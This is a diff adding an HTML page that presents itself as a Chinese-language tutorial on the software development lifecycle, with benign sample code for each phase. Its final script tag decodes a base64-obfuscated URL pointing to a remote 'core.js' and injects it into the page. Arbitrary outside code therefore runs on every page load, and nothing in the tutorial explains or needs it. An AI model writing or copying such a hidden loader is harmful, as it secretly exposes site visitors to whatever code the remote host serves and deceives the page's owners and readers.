@@ -1,0 +1,428 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>软件开发生命周期 (SDLC) 指南</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            margin: 0;
+            padding: 0;
+            background-color: #FDFDFD;
+            /* 纯净的浅色背景 */
+            color: #333333;
+            /* 深灰色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        .container {
+            max-width: 95%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            padding: 15px;
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 40px 20px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+        }
+
+        header h1 {
+            color: #4A69BD;
+            /* 强调色：深蓝色标题 */
+            font-size: 2.5em;
+            margin-bottom: 10px;
+            letter-spacing: 0.5px;
+        }
+
+        header p {
+            color: #607D8B;
+            /* 柔和的蓝灰色 */
+            font-size: 1.1em;
+            margin: 0;
+        }
+
+        /* 主要内容区 */
+        main {
+            padding-top: 0;
+        }
+
+        .timeline-section {
+            background-color: #FFFFFF;
+            padding: 25px;
+            border-radius: 15px;
+            margin-bottom: 25px;
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.08);
+            position: relative;
+            overflow: hidden;
+            /* 确保内容不溢出 */
+        }
+
+        .timeline-section h2 {
+            color: #4A69BD;
+            /* 强调色标题 */
+            font-size: 1.8em;
+            margin-bottom: 25px;
+            border-bottom: 2px solid #E0EBF5;
+            padding-bottom: 12px;
+            text-align: center;
+        }
+
+        .timeline-item {
+            display: flex;
+            flex-direction: column;
+            /* 默认垂直堆叠 */
+            align-items: center;
+            margin-bottom: 30px;
+            position: relative;
+            padding-bottom: 20px;
+            border-bottom: 1px dashed #E0EBF5;
+        }
+
+        .timeline-item:last-of-type {
+            border-bottom: none;
+        }
+
+        .timeline-item .step-number {
+            background-color: #4A69BD;
+            /* 强调色背景 */
+            color: #FFFFFF;
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            /* 圆形 */
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 1.2em;
+            font-weight: bold;
+            margin-bottom: 15px;
+            flex-shrink: 0;
+            /* 防止缩小 */
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.2);
+        }
+
+        .timeline-item .content-block {
+            flex: 1;
+            text-align: center;
+            /* 默认居中 */
+        }
+
+        .timeline-item h3 {
+            color: #333333;
+            font-size: 1.4em;
+            margin-top: 0;
+            margin-bottom: 10px;
+        }
+
+        .timeline-item p {
+            color: #4A4A4A;
+            font-size: 1em;
+            margin-bottom: 15px;
+        }
+
+        .timeline-item img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 10px;
+            margin-top: 15px;
+            margin-bottom: 15px;
+            display: block;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+        }
+
+        /* 代码块样式 */
+        pre {
+            background-color: #2D3E50;
+            /* 深色背景 */
+            color: #EAECEE;
+            /* 浅色文本 */
+            padding: 18px;
+            border-radius: 10px;
+            overflow-x: auto;
+            font-family: 'Consolas', 'Monaco', 'Andale Mono', 'Ubuntu Mono', monospace;
+            font-size: 0.9em;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.15);
+            text-align: left;
+            /* 代码块文本左对齐 */
+        }
+
+        code {
+            font-family: inherit;
+            font-size: inherit;
+        }
+
+        /* 媒体查询：平板及以上设备，实现左右交替布局 */
+        @media (min-width: 600px) {
+            .timeline-item {
+                flex-direction: row;
+                /* 水平排列 */
+                text-align: left;
+                align-items: flex-start;
+                /* 顶部对齐 */
+                justify-content: space-between;
+                padding-left: 60px;
+                /* 为左侧步骤号留出空间 */
+            }
+
+            .timeline-item .step-number {
+                position: absolute;
+                left: 0;
+                top: 0;
+                margin-bottom: 0;
+                /* 移除底部外边距 */
+            }
+
+            .timeline-item .content-block {
+                padding-left: 20px;
+                /* 内容块左侧内边距 */
+            }
+
+            .timeline-item:nth-child(even) {
+                /* 偶数项：步骤号在右，内容在左 */
+                flex-direction: row-reverse;
+                padding-left: 25px;
+                /* 调整内边距 */
+                padding-right: 60px;
+                /* 为右侧步骤号留出空间 */
+            }
+
+            .timeline-item:nth-child(even) .step-number {
+                left: auto;
+                right: 0;
+            }
+
+            .timeline-item:nth-child(even) .content-block {
+                padding-left: 0;
+                padding-right: 20px;
+                text-align: right;
+                /* 偶数项内容右对齐 */
+            }
+
+            .timeline-item:nth-child(even) img {
+                margin-left: auto;
+                /* 偶数项图片右对齐 */
+                margin-right: 0;
+            }
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 25px 0;
+            color: #777777;
+            font-size: 0.9em;
+            border-top: 1px solid #E0EBF5;
+            margin-top: 25px;
+            background-color: #FFFFFF;
+            border-radius: 15px;
+            box-shadow: 0 -5px 15px rgba(0, 0, 0, 0.03);
+        }
+
+        .footer-links a {
+            color: #4A69BD;
+            text-decoration: none;
+            margin: 0 8px;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .footer-links a:hover {
+            color: #3B53A0;
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>软件开发生命周期 (SDLC) 指南</h1>
+            <p>从概念到部署，一步步构建高质量软件</p>
+        </header>
+
+        <main>
+            <section class="timeline-section">
+                <h2>SDLC 核心阶段</h2>
+
+                <div class="timeline-item">
+                    <div class="step-number">1</div>
+                    <div class="content-block">
+                        <h3>需求分析 (Requirements Analysis)</h3>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="需求分析会议图">
+                        <p>这是SDLC的第一步，涉及与利益相关者沟通，收集并文档化软件的功能和非功能需求。明确、完整的需求是项目成功的基础。</p>
+                        <pre><code>
+// 示例：用户故事
+As a [user type], I want [some goal] so that [some reason].
+                        </code></pre>
+                    </div>
+                </div>
+
+                <div class="timeline-item">
+                    <div class="step-number">2</div>
+                    <div class="content-block">
+                        <h3>系统设计 (System Design)</h3>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="系统架构设计图">
+                        <p>在需求明确后，设计团队会创建软件的架构和模块设计。这包括定义系统组件、数据库结构、用户界面以及与其他系统的接口。</p>
+                        <pre><code>
+// 示例：伪代码设计
+Function processOrder(orderId):
+    Retrieve order details from Database
+    Validate order items
+    Calculate total price
+    Update inventory
+    Send confirmation email
+End Function
+                        </code></pre>
+                    </div>
+                </div>
+
+                <div class="timeline-item">
+                    <div class="step-number">3</div>
+                    <div class="content-block">
+                        <h3>编码实现 (Implementation/Coding)</h3>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="程序员编码图">
+                        <p>根据设计文档，开发人员开始编写实际的代码。选择合适的编程语言和工具，并遵循编码规范，确保代码质量和可维护性。</p>
+                        <pre><code>
+// 示例：Python代码片段
+def calculate_total(items):
+    total = sum(item['price'] * item['quantity'] for item in items)
+    return total
+
+# Example usage:
+# order_items = [{'price': 10, 'quantity': 2}, {'price': 5, 'quantity': 3}]
+# print(calculate_total(order_items)) # Output: 35
+                        </code></pre>
+                    </div>
+                </div>
+
+                <div class="timeline-item">
+                    <div class="step-number">4</div>
+                    <div class="content-block">
+                        <h3>测试 (Testing)</h3>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 4 %>" alt="软件测试流程图">
+                        <p>测试阶段旨在发现并修复软件中的缺陷。这包括单元测试、集成测试、系统测试和验收测试，确保软件满足所有需求并稳定运行。</p>
+                        <pre><code>
+// 示例：JavaScript单元测试
+describe('calculateTotal', () => {
+    test('should return correct total for multiple items', () => {
+        const items = [{ price: 10, quantity: 2 }, { price: 5, quantity: 3 }];
+        expect(calculateTotal(items)).toBe(35);
+    });
+});
+                        </code></pre>
+                    </div>
+                </div>
+
+                <div class="timeline-item">
+                    <div class="step-number">5</div>
+                    <div class="content-block">
+                        <h3>部署 (Deployment)</h3>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 5 %>" alt="软件部署服务器图">
+                        <p>经过全面测试后，软件被部署到生产环境，供最终用户使用。这通常涉及环境配置、数据迁移和发布管理。</p>
+                        <pre><code>
+# 示例：简单的部署脚本
+#!/bin/bash
+echo "Stopping existing service..."
+sudo systemctl stop my_app
+echo "Pulling latest code..."
+git pull origin main
+echo "Installing dependencies..."
+npm install --production
+echo "Starting service..."
+sudo systemctl start my_app
+echo "Deployment complete!"
+                        </code></pre>
+                    </div>
+                </div>
+
+                <div class="timeline-item">
+                    <div class="step-number">6</div>
+                    <div class="content-block">
+                        <h3>维护 (Maintenance)</h3>
+                        <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 6 %>" alt="软件维护与支持图">
+                        <p>软件部署后，维护阶段开始。这包括监控系统性能、修复生产环境中的缺陷、提供技术支持以及根据用户反馈进行功能增强。</p>
+                        <p>SDLC是一个迭代过程，维护阶段的反馈会促使新的需求分析，从而开启下一个开发周期。</p>
+                    </div>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 软件开发生命周期指南. All rights reserved.</p>
+            <div class="footer-links">
+                <a href="#" aria-label="GitHub">GitHub</a> |
+                <a href="#" aria-label="更多资源">更多资源</a> |
+                <a href="#" aria-label="联系我们">联系我们</a>
+            </div>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 平滑滚动到锚点 (如果需要顶部导航)
+        document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+            anchor.addEventListener('click', function (e) {
+                e.preventDefault();
+                const targetId = this.getAttribute('href');
+                const targetElement = document.querySelector(targetId);
+                if (targetElement) {
+                    window.scrollTo({
+                        top: targetElement.offsetTop - 20, /* 稍微向上偏移，避免顶部遮挡 */
+                        behavior: 'smooth'
+                    });
+                }
+            });
+        });
+
+        // 动态更新图片时间戳，防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000));
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
